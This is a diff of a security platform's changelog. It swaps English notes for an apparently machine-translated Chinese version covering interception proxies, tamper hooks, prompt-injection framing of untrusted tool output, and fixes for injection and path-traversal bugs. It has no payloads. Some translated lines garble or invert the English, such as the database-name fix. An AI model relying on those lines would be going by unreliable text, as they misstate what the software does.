+- **选择加入约束 Go 篡改钩子 — 后端、API 和跟踪 (P4.2 PR1)**：选择加入 `ARTEX_TAMPER_HOOKS_ENABLED=1` 后面（默认情况下关闭；标记关闭加载零钩子并保持无钩子基线不变）。添加一个小型、确定性、零依赖的 Go 子集评估器（`traffic/hookvm`，通过带有排序映射迭代的 `go/parser` 进行解析，硬 100k 步骤/每钩 25 毫秒/每阶段 100 毫秒/4 MiB 内存边界，以及 AST 拒绝 FS/network/exec/env/time/rand/goroutine/channel/defer/goto/global-var/pointer/switch 构造）。仅操作员挂钩（不是代理工具）静态存储在 `traffic_tamper_hooks` 和 `traffic_tamper_hook_versions`（迁移 `0011_traffic_tamper_hooks.sql`）中，通过 `/api/traffic/hooks*`（CRUD、切换、版本历史记录、回滚、空运行）进行管理，使用 `traffic/rewrite` 匹配器进行预过滤，在每个阶段的声明性重写规则之后执行（仅在失败时打开） 0.7；binary/compressed/>1 MiB 主体被跳过；受污染的敏感字段保持 HMAC 屏蔽），并在 SQLite `exchange_rewrites` 中进行跟踪（`source_kind`、`hook_id`、`hook_version`）。参见 `docs/traffic-tamper-hooks.md`。
+- **选择加入 SOCKS5 UDP ASSOCIATE 和原始 UDP 记录 (P4.1c)**：启用流量捕获时，设置 `ARTEX_SOCKS5_UDP_ENABLED=1` 会在 SOCKS5 侦听器上启用 RFC 1928 `UDP ASSOCIATE`（`0x03`，首先是 IPv4）（默认情况下关闭：标志关闭）没有侦听器启动；当 SOCKS5 TCP 打开且 UDP 关闭时，`UDP ASSOCIATE` 返回 `0x07` 并且没有打开 UDP 套接字）。在使用现有目标门 (`intercept.Interceptor.ResolveUDP4` / `intercept.PinnedUDP4Resolver`) 和出口调控器 (`egress.Do`) 转发之前强制执行每个数据报目标策略，丢弃拒绝的数据报而无需直通；限制关联（`UDPMaxDatagrams`、`UDPMaxBytes`、`UDPIdleTimeout`）并使用 TCP 控制连接将其拆除；删除 `FRAG != 0` 且不进行碎片重组；并在 SQLite `raw_udp_datagrams` 中单独记录每个转发的数据报，并具有上限预览和原子 `_blobs` 引用，而无需编写 HTTP `exchanges` 行或 PG 迁移。透明 UDP (`IP_RECVORIGDSTADDR`) 被推迟到 C2。参见 `docs/traffic-socks5-udp.md`。
+- **选择加入 Linux 透明 TCP 入站和原始 TCP 记录 (P4.1b)**：在 Linux 上启用流量捕获时，设置 `ARTEX_TRANSPARENT_TCP_ENABLED=1`（默认情况下环回 `127.0.0.1:1081`）或 `ARTEX_TRANSPARENT_TCP_ADDR=<ipv4:port>` 启动由操作员管理的 `iptables`/`nftables` `REDIRECT` 规则提供的 IPv4 透明 TCP 侦听器（默认情况下关闭； ARTEX 永远不会触及主机防火墙；仅对于运营商的重定向规则需要 root/`CAP_NET_ADMIN`；不包括在内）。通过具有自重定向循环保护的 `SO_ORIGINAL_DST` 恢复原始 IPv4 目标，重用 P4.1a 目标门 (`intercept.Interceptor.DialSOCKS5`)、出口调节器 (`egress.Do`)、半关闭中继边界和 SQLite `raw_tcp_streams` 存储（原子 `_blobs` 溢出、无 HTTP `exchanges` 行、无 PostgreSQL 迁移）。参见 `docs/traffic-transparent.md`。
+- **选择加入 SOCKS5 入站代理和原始 TCP 记录 (P4.1a)**：启用流量捕获时，设置 `ARTEX_SOCKS5_ENABLED=1`（默认情况下环回 `127.0.0.1:1080`）或 `ARTEX_SOCKS5_ADDR=<addr>` 会启动 RFC 1928 SOCKS5 `CONNECT` 侦听器以及 HTTP 记录代理（通过关闭）默认；HTTP 代理和代理代理环境变量未更改；如果禁用流量记录，则侦听器不会启动）。接受环回 no-auth 和 RFC 1929 username/password 而不验证凭据（在用户名中携带 `artex-pace`；因此绑定到非环回地址会暴露未经身份验证的代理，尽管目标门和调控器仍然适用），使用 `0x07` 拒绝 `BIND`/`UDP ASSOCIATE`，强制执行现有目标门（`intercept.Interceptor.DialSOCKS5` / `intercept.PinnedDialer`）和出口调控器（`egress.Do`）在拨号之前，以 concurrency/byte/idle/handshake 边界中继半封闭感知的 TCP，并在 SQLite `raw_tcp_streams` 中为每个连接记录一行，并带有上限定向预览和原子（临时+重命名）`_blobs` 引用，而无需写入 HTTP `exchanges` 行。参见 `docs/traffic-socks5.md`。
+- **选择加入工作缓存前缀拆分（P3.5 阶段 C）**：设置 `ARTEX_CACHE_PREFIX=1`（默认情况下关闭）会将 `DynamicBoundary = 1` 处的 `worker` 系统提示拆分为同级可共享静态前缀 (`body + untrustedContentTail + workerTrafficBlock`) 和每个意图的动态后缀（`workerArtifactSpec(runDir)` 到 `<available-deferred-tools>`），而无需重新排序部分或更改可见的连接提示文本。计划者、主代理、聊天和目标不变；引用 `{{.Now}}` 的自定义工作提示在静态段中保持不稳定。参见 `docs/context-telemetry.md`。
+- **选择加入 LLM 上下文大小遥测（P3.5 阶段 A）**：设置 `ARTEX_CONTEXT_TELEMETRY=1`（默认情况下关闭）记录每次调用请求部分字节大小（`system_static`/`system_dynamic` 在 `DynamicBoundary` 处拆分、按角色序列化 `tools`、`messages`、`tool_result` 子集和 `last_message_bytes`）、tool/message 计数，以及新 `llm_context` 表（迁移 `0009_llm_context.sql`）中的 token/cache 用法，prompt/behavior 更改为零且存储内容为零，与 `llm_record` 无关。 `GET /api/llm/context/summary` 聚合输入百分位数 (`p50`/`p90`/`p99`)、实际 `input_tokens` 的按比例部分份额、`(worker, model)` 的 `cache_read/input` 比率以及首要任务。参见 `docs/context-telemetry.md`。
+- **HAR 1.2 流量导入和导出**：`POST /api/traffic/import/har` 导入具有确定性 `har-<sha256>` ID 的原始 HAR 1.2 JSON 捕获（最多 32 MiB / 2,000 个条目 / 32 MiB 解码主体）（以及 ARTEX 导出的 `_artexExchangeId` 保留）因此不同的同一秒交换往返而不会崩溃）、base64 解码、`postData.params` 和 `cookies` 数组回退、URL 用户信息剥离、blob 溢出超过 256 KiB 以及全文索引，而不应用捕获重写规则（`exchange_rewrites` 保持为空）；每个条目的错误与 `imported`/`skipped`/`failed` 计数一起报告。 `GET /api/traffic/export/har` 以稳定的 `(ts, id)` 顺序将过滤后的流量（重用 `GET /api/traffic` 过滤器）导出为兼容的 HAR 1.2 文档（具有用于未记录计时和标头大小的显式未知占位符），将 UTF-8 主体编码为文本，将二进制主体编码为 base64，上限为 1,000 个条目/20 MiB 原始数据headers+body（31 MiB JSON backstop，保证在 32 MiB 导入限制下），通过 `X-ARTEX-HAR-*` 标头和 `_truncated`/`_truncatedReason`/`_totalMatched` 字段进行显式截断报告。流量页面添加 **导入 HAR** 和 **导出 HAR** 控件。参见 `docs/traffic-har.md`。
+- **捕获代理重写规则、存储和 API**：`GET`、`POST`、`PUT` 和 `DELETE /api/traffic/rewrite-rules` 和 `POST /api/traffic/rewrite-rules/{id}/toggle` 管理与请求或响应（方法、主机、URL、标头、正文、状态）匹配的规则并描述重写（方法、路径和查询、标头、正文、状态）。规则在保存时进行验证，限制为 100 个，其中启用 50 个，创建时禁用，并存储在新表 `traffic_rewrite_rules`（迁移 `0005_traffic_rewrite_rules.sql`）中，其中 `matchers` 和 `actions` 静态加密。标记为 `sensitive` 的操作的值永远不会返回，并且在没有它的情况下发送的更新将保留存储的值。服务器在启动时和每次更改后编译启用的规则，并将快照传递给代理。代理从下一个条目开始应用它们。参见 `docs/traffic-rewrite-rules.md`。
+- **应用捕获代理重写规则**：捕获代理在将每个 HTTP 请求发送到目标之前将启用的规则应用于每个 HTTP 请求，并在每个响应到达客户端之前将其应用到每个响应。运行的每个操作都记录在与交换相同的事务中的新表 `exchange_rewrites` 中，`traffic_get` 显示 `REWRITTEN` 行，而 `traffic_search` 永远找不到规则写入的值。 SSE 状态和标头在流开头重写。 **WebSocket 握手不会被重写**：捕获库在升级后运行其挂钩，因此状态和标头无法更改，并且帧通过不变。 **5 MiB 或更多的响应将原封不动地转发，并且不会完整记录，因为库不会为它们调用响应挂钩。原始请求的快照上限为 1024 个条目和 64 MiB。默认情况下，重放 (`POST /api/traffic/replay`) 通过由代理无条件剥离的内部 `X-ARTEX-Replay-Nonce` 标头绕过捕获重写规则，并在使用 `apply_rules: true` 选择加入时应用规则（重放面板中的 **应用捕获重写规则** 复选框）。 `GET /api/traffic` 公开代理的 `rewrite` 计数器（`large_responses`、`capacity_refusals`、`tombstone_drops`、`conversions`、`sweeps`），用 `rewritten` 标记每个交换行，用 `rewritten=all|rewritten|original` 进行过滤（也接受 `true`/`false`），用过滤器控件和行徽章显示在流量页面上。流量档案导出版本 2 与每个交换 `rewritten` 和排序不同的应用 `rewrite_rule_ids`，同时保持确定性和向后兼容版本 1 档案。规则管理 Web UI 稍后推出。
+- **批量查找状态** (#298)：在查找结果表中选择查找结果，并对所有查找结果应用一项处理，一次事务中每次调用最多 500 个处理；每行仍然经历单决策通知语义，并且更改被镜像到其探索节点 (#289)。
+- **流消息方向过滤器** (#379)：`GET /api/traffic/stream` 和 `traffic_messages` 代理工具采用可选的 `direction`（`c2s` 或 `s2c`），仅列出 WebSocket 或 SSE 对话的一侧。 `total` 和 `offset` 适用于过滤列表，每行在整个流中保留其 `seq`，而 `meta` 行（超过记录器限制的消息）保留在过滤页面中。任何其他值都是 400 (API) 或工具错误。
+- **流量重放** (#266)：重放流量详细信息中记录的请求及其方法、URL、标头和存储的正文；仅加载正文预览时重播被禁用。
+- **在报告中查找证据强度** (#268)：Markdown 报告和导出在其验证状态旁边显示每个发现的证据强度。
+- **选择加入 Keenable 网络搜索后端** (#295)：搜索工具与 Brave 和 Tavily 一起获得 Keenable；密钥加密存储，可独立清除。
+- **持久活动发件箱** (#300)：无法存储的活动行将写入新的 `activity_outbox` 表（迁移 `0006_activity_outbox.sql`）并在下次启动时重播一次。服务器在耗尽之前停止接受新工作，并且关闭取消会使正在进行的意图声明保持运行，因此下次启动可以将其重置为打开，而不是将其记录为已完成或已阻止。
+- **LLM 模型搜索** (#284)：系统 → LLM 模型选择器可以搜索模型列表，并且 API-key 字段选择退出密码管理器自动填充。
+- **查找报告状态** (#308)：结果带有 `report_state` (`none`、`submitted`、`accepted`、`rejected`、`duplicate`)，用于发送到错误赏金计划的内容，与分类状态分开；批量更新接受这两个字段，并且恢复较旧的存档会填充 `none`（迁移 `0007_finding_report_state.sql`）。
 
-### Changed
+### 改变了
 
-- **`record_fact` is facts-only** (#410, #282): the tool publishes and accepts facts only; asset writes go through `insert_assets`.
-- **Web dependency lockfile** (#438): `source-map-js` 1.2.4 and `baseline-browser-mapping` 2.11.39, past their denial-of-service advisories; `npm audit --omit=dev` is clean.
-- **Build and supply-chain hardening** (#408, #416, #419, #420): tool and Node digests are pinned instead of fetching their checksums, `npm ci` runs with `--ignore-scripts` in the build, install and update stages, the web build disables Next.js telemetry, and the api-recon skill lockfile points at the public npm registry.
-- **Password changes revoke sessions**: a password change stores a monotonic `auth.password_version` in the same transaction as the hash. Tokens carry that version, so a token from an older version is rejected, including when two changes land in the same second. `reset-password.sh` writes the same counter and requires an ARTEX restart, because the process reads the version at startup. A failed write leaves the previous session valid. Log, activity, and side-question streams re-check the token and close after the version moves. If the version cannot be read at startup, sessions are rejected until the next login reads it.
-- **Task budgets survive a restart**: planner, worker, judge, and compactor rows in `llm_usage` are counted back into `ARTEX_TASK_BUDGET_*`. A restored task already inside the wrap-up reserve only has that reserve left, so the run wraps up instead of starting another worker. The per-worker estimate is not restored and starts from the defaults (50,000 tokens and 10 turns) until a worker finishes in this process. Chat, goal decomposition, and side questions stay outside the cap.
-- **Untrusted-output boundary is now on by default**: Norma frames tool results for the worker, planner, chat and main agent unless `ARTEX_UNTRUSTED_BOUNDARY` is set to `0`, `false`, `off` or `no`. It was opt-in via `ARTEX_UNTRUSTED_BOUNDARY=1` in 0.6.0 (#166); the default flips here (#203).
-- **Versioned migrations**: the `db` package applies numbered `db/migrations/NNNN_slug.sql` files once, in order, under the schema advisory lock, and records a SHA-256 checksum in `schema_migrations`; missing, renamed, changed or out-of-order migrations fail closed (#226).
-- **Coverage graph performance**: the coverage graph batches its connector lookups (three queries instead of one per root and per company) and adds the partial index `idx_ts_icp`; on a task of about 3,000 assets the p50 dropped from 126 ms to 27 ms and the queries per call from 221 to 3 (#230).
-- **Request body bounds** (#305): JSON request bodies decode at most 32 MiB, every non-multipart body is capped, and an oversized body answers 413 instead of a generic bad request. `ReadTimeout` bounds how long headers and the body may take to arrive without cutting a handler that is already running.
-- **Chat attachments up to 512 MiB** (#252): the client, server, compose file and reverse-proxy sample agree on a 512 MiB combined multipart limit.
-- **MITM passthrough TTL** (#306): a host that cannot be intercepted is tunnelled for one minute, then interception is tried again; an expired mark counts as intercepted.
-- **Norma v0.4.11** (#294).
-- **CI**: the suite also runs on the latest Go release as an advisory job, the rewrite-rule engine runs under the race detector, and the gzip/compression fixtures no longer depend on the local Go version (#279, #278).
-- **Repository hygiene** (#275): `docs/` is no longer ignored, and contributing documents the 7-open-pull-request cap (#307).
+- **`record_fact` 仅包含事实**（#410、#282）：该工具仅发布和接受事实；资产写入通过 `insert_assets`。
+- **Web 依赖项锁定文件** (#438)：`source-map-js` 1.2.4 和 `baseline-browser-mapping` 2.11.39，超出了其拒绝服务建议； `npm audit --omit=dev` 很干净。
+- **构建和供应链强化**（#408、#416、#419、#420）：工具和节点摘要被固定而不是获取其校验和，`npm ci` 在构建、安装和更新阶段与 `--ignore-scripts` 一起运行，Web 构建禁用 Next.js 遥测，并且 api-recon 技能锁定文件指向公共 npm注册表。
+- **密码更改撤销会话**：密码更改将单调 `auth.password_version` 存储在与哈希相同的事务中。令牌携带该版本，因此旧版本的令牌会被拒绝，包括同一秒发生两个更改时。 `reset-password.sh` 写入相同的计数器并需要 ARTEX 重新启动，因为该进程在启动时读取版本。写入失败会使前一个会话保持有效。日志、活动和附带问题流重新检查令牌并在版本移动后关闭。如果启动时无法读取该版本，会话将被拒绝，直到下次登录读取它为止。
+- **任务预算在重新启动后仍然存在**：`llm_usage` 中的规划器、工作器、判断器和压缩器行将重新计入 `ARTEX_TASK_BUDGET_*`。已在总结保留内的已恢复任务仅剩下该保留，因此运行将结束，而不是启动另一个工作线程。每个工作人员的估计不会恢复，而是从默认值（50,000 个代币和 10 轮）开始，直到工作人员完成此过程。聊天、目标分解和附带问题不属于上限。
+- **不受信任的输出边界现在默认处于打开状态**：Norma 为工作人员、规划人员、聊天人员和主代理构建工具结果，除非 `ARTEX_UNTRUSTED_BOUNDARY` 设置为 `0`、`false`、`off` 或 `no`。它是通过 0.6.0 (#166) 中的 `ARTEX_UNTRUSTED_BOUNDARY=1` 选择加入的；默认在这里翻转（#203）。
+- **版本化迁移**：`db` 包在架构咨询锁下按顺序应用编号的 `db/migrations/NNNN_slug.sql` 文件一次，并在 `schema_migrations` 中记录 SHA-256 校验和；丢失、重命名、更改或无序迁移无法关闭 (#226)。
+- **覆盖图性能**：覆盖图对其连接器查找进行批处理（三个查询，而不是每个根和每个公司一个）并添加部分索引 `idx_ts_icp`；在大约 3,000 个资产的任务中，p50 从 126 毫秒下降到 27 毫秒，每次调用的查询从 221 下降到 3 (#230)。
+- **请求正文边界** (#305)：JSON 请求正文最多解码 32 MiB，每个非多部分正文都有上限，并且过大的正文会回答 413，而不是一般的错误请求。 `ReadTimeout` 限制了在不切断已经运行的处理程序的情况下标头和正文可能需要多长时间才能到达。
+- **聊天附件最大为 512 MiB** (#252)：客户端、服务器、撰写文件和反向代理示例同意 512 MiB 组合多部分限制。
+- **MITM透传TTL**（#306）：对无法拦截的主机进行隧道传输一分钟，然后再次尝试拦截；过期的标记被视为被拦截。
+- **标准 v0.4.11** (#294)。
+- **CI**：该套件还作为咨询作业在最新的 Go 版本上运行，重写规则引擎在竞赛检测器下运行，并且 gzip/compression 固定装置不再依赖于本地 Go 版本（#279、#278）。
+- **存储库卫生** (#275)：`docs/` 不再被忽略，并且贡献文档 7-open-pull-request 上限 (#307)。
 
-### Fixed
+### 固定
 
-- **Compose private model endpoints** (#406): `ARTEX_LLM_PRIVATE_ENDPOINTS` is passed to the artex container, so the private endpoint allow-list works in the Compose deployment.
-- **Bash exit 127 in transcripts** (#398): the session transcript explains a 127 exit as a missing command and shows the matching hint.
-- **LLM usage status on early stream exit**: when a consumer stops reading a stream before `message_stop`, the recorder now stores the `llm_usage` row as `error` at that point, whether or not the context was cancelled, instead of inferring the status from `ctx.Err()` in a deferred call. `TestSideUsageRecordedOnceOnConsumerCancellation` runs again (follow-up to #9).
-- **RSI lesson trust**: the planner overview carries each finding's triage status, and `prove_goal` refuses a `false_positive`, `duplicate`, or `ignored` finding. A lesson with no company is visible only to tasks that also have no company. Retracted evidence stays on the row with `withdrawn_at` set, extraction runs when a disposition changes or a retest completes, and it still withdraws evidence after a task gains a second company. The rendered lesson block is capped in characters, not bytes.
-- **Workspace and skill symlink confinement**: workspace file operations, the skill file APIs and the skill loader resolve symlinks in every path component and refuse a target outside their root, so a link planted in the workspace or a skill directory cannot expose another file.
-- **Target gate behind proxies**: a target approval is name-only whenever a proxy is in the path, including the recording proxy, the global egress proxy and a custom tool's own proxy, so the gate never claims an IP binding the proxy does not enforce.
-- **Remote MCP response bound**: Streamable HTTP JSON-RPC bodies and SSE data payloads are refused above 8 MiB, so a remote MCP server cannot force an unbounded decode.
-- **LLM response capture bound**: each recorded provider attempt keeps at most 1 MiB, and a call keeps at most 8 attempts, so a large or retrying stream cannot grow the recorder without bound. The live stream is unchanged.
-- **Intercept audit ring**: `preToolUse` records allow only after intercept and the target gate decide, so a blocked call no longer leaves a leftover allow row in `Guard.Audit()`.
-- **DSN password redaction**: `config.Redact` now masks libpq `password=` keywords and `?password=` query values as well as URL userinfo, so a ping-failure log cannot print the database password.
-- **Asset DSL nesting**: `ParseDSL` refuses queries longer than 4 KiB or nested more than 32 parentheses deep, so a crafted `dsl` cannot grow the goroutine stack without bound.
-- **Retry-After overflow**: a 429/503 `Retry-After` of huge seconds no longer wraps `time.Duration` into a tiny delay. Values above `MaxDelay` are not retried.
-- **Conversation message pages**: `GET /api/conversations/{id}/messages` clamps `limit` (200 for history, 1000 for `?since=`), so a huge query cannot load the whole transcript in one response.
-- **Findings CSV formula cells**: `FindingsCSV` prefixes name, class, summary, task, and other text fields that start with `=`, `+`, `-`, `@`, tab, or CR so Excel/LibreOffice do not evaluate them as formulas when the export is opened.
-- **Asset service links**: the Services tab only uses an asset URL as `href` when it is `http:` or `https:`. `javascript:`, `data:`, and other schemes render as text.
-- **Chat session directories**: `ChatAgent.Chat` accepts only `[A-Za-z0-9_-]` session ids (at most 64 bytes) before joining them under `<workDir>/sessions`, so `..` and path separators cannot escape that directory.
-- **Change-password rate limit**: `POST /api/auth/change-password` uses the same limiter as login, keyed by client IP and by the session token, so a stolen session cannot guess the current password without backoff.
-- **Ingested traffic headers**: `RecordExternal` rejects a method that is not an HTTP token and header names or values that contain CR, LF, or NUL, matching Replay, so ingested exchanges cannot inject extra header lines into stored evidence.
-- **Browser MCP starts offline** (#329): the seeded `browser` MCP ran `npx @playwright/mcp`, which contacts the npm registry on every start even with the package installed globally, and Playwright MCP defaulted to a Chrome channel the image does not ship. It now runs the image's `playwright-mcp` binary with `--headless --browser chromium`. Existing databases that still have a stock `npx @playwright/mcp` row (including the common `-y` form) or a `playwright-mcp` row with no `--browser` are rewritten once; any other command or package is left alone. The image also installs the Chromium build `@playwright/mcp` and `@playwright/cli` expect, which is not the same build `playwright install` puts in the cache.
-- **CREATE DATABASE identifiers**: `ensureDatabase` now builds the statement with `pgx.Identifier`, which quotes the DSN database name and doubles any embedded quote, so the name cannot close the identifier. No database name PostgreSQL accepts is refused, so existing installs with a hyphen, a dot or non-ASCII characters keep starting.
-- **ask_operator image_path**: the screenshot path must resolve inside the run directory of the agent that asks (`<data>/tasks/<id>/i<N>` for a worker, `<data>/tasks/<id>/main` for the main agent). A relative path resolves from that directory and an absolute path must be inside it; `..` segments and symlinks that leave it are refused, so the tool cannot copy an arbitrary server image into the operator transcript. The copy is staged in `<data>/tasks/<id>/uploads`.
-- **ask_operator image_path, behavior change**: a worker that passed `i<N>/shot.png` relative to the task directory must now pass `shot.png` from its working directory, or an absolute path inside its run directory.
-- **insert_assets fail-closed**: when intercept or task allow/block rules cannot be loaded, `insert_assets` refuses the whole call instead of evaluating an empty rule set (which allowed every asset). The tool result does not include the underlying database error.
-- **BlobRange length no longer wraps int64**: `offset+length > size` overflowed when length was near MaxInt64, so the cap was skipped and `make([]byte, length)` could exhaust memory. The bound is now `length > size-offset`.
-- **PostgreSQL text[] literals escape backslashes**: `marshalStringArray` quoted double quotes but not backslashes, so a value ending in `\"` could close the current array element and inject another. It now doubles backslashes before quotes, matching `marshalJSONBArray`.
-- **Browser MCP env null no longer crashes startup**: a stored MCP `env` of JSON `null` unmarshaled into a nil map, and `syncBrowserMCPProxy` then assigned `NODE_EXTRA_CA_CERTS` when traffic capture was on, panicking the process on every start. `decodeStrMap` now always returns a writable map.
-- **Provider refusals reported as refusals**: a turn the provider's safety system declined (Anthropic `stop_reason: "refusal"`, OpenAI-compatible `finish_reason: "content_filter"`) has no text and no tool calls, so it ended as `completed` with "the model ended this turn normally", and the idle-turn rerun resent the same conversation up to the empty-response retry count, where it is expected to be refused again. The LLM recorder now hands each call's stop reason to the run (`llmrec.WithStopSink`, `agent.WithStopTracker`). After a refusal the idle-turn rerun is skipped, and the run summary says the provider refused the turn and the intent was not completed.
-- **LLM health badge on every task path**: `/system/llm/` read a breaker state that only the failover Pool wrote, so a profile used by an explicit task chain, by a bound agent with failover off, or as the global provider stayed "Healthy" through a real outage. Every task LLM attempt now records its outcome through the same policy the Pool uses, keyed by the profile that served it. The LLM recording page also explains an empty list when the `llm_record` toggle is off instead of looking broken.
-- **LLM health persistence** (#304): persisted breaker rows are applied in sequence at startup and written before the database closes, and a slow write no longer holds the registry lock while it runs.
-- **Skill visibility survives restarts**: turning a skill off now writes an explicit disabled row instead of deleting it, so the startup seed, which only inserts missing rows, can no longer bring the skill back. Skills that were turned off before this version have no row to keep, so they come back once after the upgrade and must be turned off again.
-- **Browser extension traffic capture**: CDP delivers `Network.responseReceived` response headers as an object, not an array of `{name, value}` records, so the extension threw on every response and never queued an exchange. It now accepts both shapes and lower-cases names before the body-capture gate, so captures work again and `content-type` correctly controls body capture.
-- **bbot on arm64**: the image now builds on arm64 hosts such as Apple Silicon. bbot's `gowitness` downloaded an x86-64 Chrome and `retirejs` an x86-64 Node, which can't run there, so the build failed. On arm64 the image uses Debian's `chromium` for gowitness and an arm64 Node for retirejs, and the build check now covers `retirejs` too. amd64 builds are unchanged.
-- **Auto-scope hygiene**: auto `task_scope` rows count for coverage and untested assets only under a declared root, and direct coverage counts anchored assets through fact anchors only; the scope is described as "coverage scope, not enforced" (#196).
-- **Enrich HTTP probe**: it now dials through `intercept.PinnedDialer`, so the target gate applies and a probe without a target scope is refused (#198).
-- **Agent hook data races**: the eight package-level hooks are synchronised, so a second wire-up no longer races tasks that already read them (#227).
-- **Coverage flag read failure** (#303): asset-coverage tools stay available when the coverage flag cannot be read, and a failed read no longer disables coverage for the task.
-- **RSI lesson correctness** (#287, #290): lessons are scoped from `task_scope`, UTF-8 is no longer split mid-character, caution lessons are looked up by cue, lesson evidence and every retest are retracted when a finding's disposition reverses, and extraction is skipped on a task with more than one company.
-- **Finding disposition mirror** (#289): finding triage is mirrored onto its exploration node, so the graph and the findings table agree.
-- **RSI lessons in the data envelope** (#288): lesson text reaches the planner and worker inside the same nonce-framed envelope as other target-derived content.
-- **Intent summaries framed** (#311): the intent summary on the worker-finished and finding lines, and the summaries in `graph_overview`, now reach the planner inside the nonce frame; the structured intent fields stay in the plain JSON, and the operator-typed deletion reason stays outside.
-- **LLM pool context window** (#286): the pool and side-question paths use the model's real context window instead of a default when computing compression thresholds.
-- **Sensitive rewrite values** (#273 follow-ups): a kept sensitive value is matched on action type, header name and regex, and a host change is refused while a stored sensitive value is kept.
-- **Triage bot context** (#274): the PR triage bot receives a directory map instead of a truncated file list.
+- **Compose 私有模型端点** (#406)：`ARTEX_LLM_PRIVATE_ENDPOINTS` 被传递到 artex 容器，因此私有端点允许列表在 Compose 部署中起作用。
+- **脚本中的 Bash exit 127** (#398)：会话脚本将 127 退出解释为缺少命令并显示匹配的提示。
+- **早期流退出时的 LLM 使用状态**：当使用者在 `message_stop` 之前停止读取流时，记录器现在将 `llm_usage` 行存储为 `error`，无论上下文是否被取消，而不是在延迟调用中从 `ctx.Err()` 推断状态。 `TestSideUsageRecordedOnceOnConsumerCancellation` 再次运行（#9 的后续）。
+- **RSI 课程信任**：规划器概述包含每个结果的分类状态，并且 `prove_goal` 拒绝 `false_positive`、`duplicate` 或 `ignored` 结果。没有公司的课程仅对也没有公司的任务可见。撤回的证据保留在设置了 `withdrawn_at` 的行中，当处置发生更改或重新测试完成时，提取就会运行，并且在任务获得第二家公司后，它仍然会撤回证据。渲染的课程块以字符为上限，而不是字节。
+- **工作空间和技能符号链接限制**：工作空间文件操作、技能文件 API 和技能加载程序解析每个路径组件中的符号链接并拒绝其根目录之外的目标，因此植入工作空间或技能目录中的链接无法公开其他文件。
+- **代理背后的目标网关**：只要代理位于路径中，包括记录代理、全局出口代理和自定义工具自己的代理，目标批准都是仅名称的，因此网关永远不会声明代理不强制执行的 IP 绑定。
+- **远程 MCP 响应绑定**：可流式传输的 HTTP JSON-RPC 主体和 SSE 数据负载在超过 8 MiB 时被拒绝，因此远程 MCP 服务器无法强制进行无限制解码。
+- **LLM 响应捕获绑定**：每个记录的提供程序尝试最多保留 1 MiB，并且调用最多保留 8 次尝试，因此大型或重试流无法无限制地增加记录器。直播内容没有变化。
+- **拦截审计环**：`preToolUse` 记录仅在拦截和目标门决定后才允许，因此被阻止的调用不再在 `Guard.Audit()` 中留下剩余的允许行。
+- **DSN 密码编辑**：`config.Redact` 现在屏蔽 libpq `password=` 关键字和 `?password=` 查询值以及 URL 用户信息，因此 ping 失败日志无法打印数据库密码。
+- **资产 DSL 嵌套**：`ParseDSL` 拒绝超过 4 KiB 的查询或嵌套深度超过 32 个括号，因此精心设计的 `dsl` 无法无限制地增长 goroutine 堆栈。
+- **溢出后重试**：大秒的 429/503 `Retry-After` 不再将 `time.Duration` 包装成微小的延迟。不会重试高于 `MaxDelay` 的值。
+- **对话消息页面**：`GET /api/conversations/{id}/messages` 限制 `limit`（历史记录为 200，`?since=` 为 1000），因此大型查询无法在一次响应中加载整个记录。
+- **结果 CSV 公式单元格**：`FindingsCSV` 为名称、类、摘要、任务和其他以 `=`、`+`、`-`、`@`、tab 或 CR 开头的文本字段添加前缀，因此打开导出时 Excel/LibreOffice 不会将它们计算为公式。
+- **资产服务链接**：当资产 URL 为 `http:` 或 `https:` 时，“服务”选项卡仅将其用作 `href`。 `javascript:`、`data:` 和其他方案呈现为文本。
+- **聊天会话目录**：`ChatAgent.Chat` 在将它们加入到 `<workDir>/sessions` 下之前仅接受 `[A-Za-z0-9_-]` 会话 ID（最多 64 个字节），因此 `..` 和路径分隔符无法转义该目录。
+- **更改密码速率限制**：`POST /api/auth/change-password` 使用与登录相同的限制器，由客户端 IP 和会话令牌作为密钥，因此被盗会话无法在没有退避的情况下猜出当前密码。
+- **摄取的流量标头**：`RecordExternal` 拒绝不是 HTTP 令牌的方法以及包含 CR、LF 或 NUL 的标头名称或值，与重播匹配，因此摄取的交换无法将额外的标头行注入到存储的证据中。
+- **浏览器 MCP 离线启动** (#329)：种子 `browser` MCP 运行 `npx @playwright/mcp`，即使全局安装了软件包，它也会在每次启动时联系 npm 注册表，并且 Playwright MCP 默认为图像不提供的 Chrome 通道。现在，它使用 `--headless --browser chromium` 运行图像的 `playwright-mcp` 二进制文件。仍然具有库存 `npx @playwright/mcp` 行（包括常见的 `-y` 形式）或没有 `--browser` 的 `playwright-mcp` 行的现有数据库将被重写一次；任何其他命令或包都不会发生。该映像还安装了期望的 Chromium 版本 `@playwright/mcp` 和 `@playwright/cli`，这与放入缓存中的版本 `playwright install` 不同。
+- **CREATE DATABASE 标识符**：`ensureDatabase` 现在使用 `pgx.Identifier` 构建语句，该语句引用 DSN 数据库名称并将任何嵌入的引号加倍，因此该名称无法关闭标识符。 PostgreSQL 接受的任何数据库名称都将被拒绝，因此带有连字符、点或非 ASCII 字符的现有安装将继续启动。
+- **ask_operator image_path**：屏幕截图路径必须在请求的代理的运行目录内解析（`<data>/tasks/<id>/i<N>` 表示工作线程，`<data>/tasks/<id>/main` 表示主代理）。相对路径从该目录解析，并且绝对路径必须位于其中； `..` 段和离开它的符号链接被拒绝，因此该工具无法将任意服务器映像复制到操作员记录中。该副本在 `<data>/tasks/<id>/uploads` 中上演。
+- **ask_operator image_path，行为更改**：传递相对于任务目录的 `i<N>/shot.png` 的工作人员现在必须从其工作目录传递 `shot.png`，或其运行目录内的绝对路径。
+- **insert_assets 失败关闭**：当无法加载拦截或任务 allow/block 规则时，`insert_assets` 拒绝整个调用，而不是评估空规则集（允许每个资产）。工具结果不包括底层数据库错误。
+- **BlobRange 长度不再包含 int64**：当长度接近 MaxInt64 时，`offset+length > size` 会溢出，因此会跳过上限，并且 `make([]byte, length)` 可能会耗尽内存。现在的界限是 `length > size-offset`。
+- **PostgreSQL text[] 文字转义反斜杠**：`marshalStringArray` 引用双引号，但不引用反斜杠，因此以 `\"` 结尾的值可以关闭当前数组元素并注入另一个元素。现在，它在引号前加双反斜杠，匹配 `marshalJSONBArray`。
+- **浏览器 MCP env null 不再使启动崩溃**：存储的 JSON `null` 的 MCP `env` 被解组到 nil 映射中，然后当流量捕获打开时，`syncBrowserMCPProxy` 分配 `NODE_EXTRA_CA_CERTS`，从而在每次启动时使进程陷入恐慌。 `decodeStrMap` 现在始终返回可写映射。
